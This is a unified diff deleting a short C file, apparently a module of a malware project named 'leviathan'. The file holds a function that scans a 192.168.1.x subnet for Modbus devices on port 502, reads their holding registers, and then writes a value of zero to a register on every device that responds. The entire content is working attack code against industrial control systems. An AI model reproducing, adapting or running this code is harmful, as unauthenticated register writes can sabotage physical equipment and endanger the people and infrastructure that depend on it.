@@ -1,2 +1,0 @@
-#include "../include/leviathan.h"
-void dv_modbus(void){for(int i=1;i<255;i++){char ip[16];snprintf(ip,16,"192.168.1.%d",i);SOCKET s=socket(AF_INET,SOCK_STREAM,0);struct sockaddr_in a={AF_INET,htons(502)};a.sin_addr.s_addr=inet_addr(ip);if(connect(s,(struct sockaddr*)&a,sizeof(a))==0){u8 req[]={0,1,0,0,0,6,1,3,0,0,0,10};send(s,(char*)req,12,0);u8 resp[256];if(recv(s,(char*)resp,255,0)>0){u8 exp[]={0,2,0,0,0,6,1,6,0,1,0,0};send(s,(char*)exp,12,0);}}closesocket(s);}}
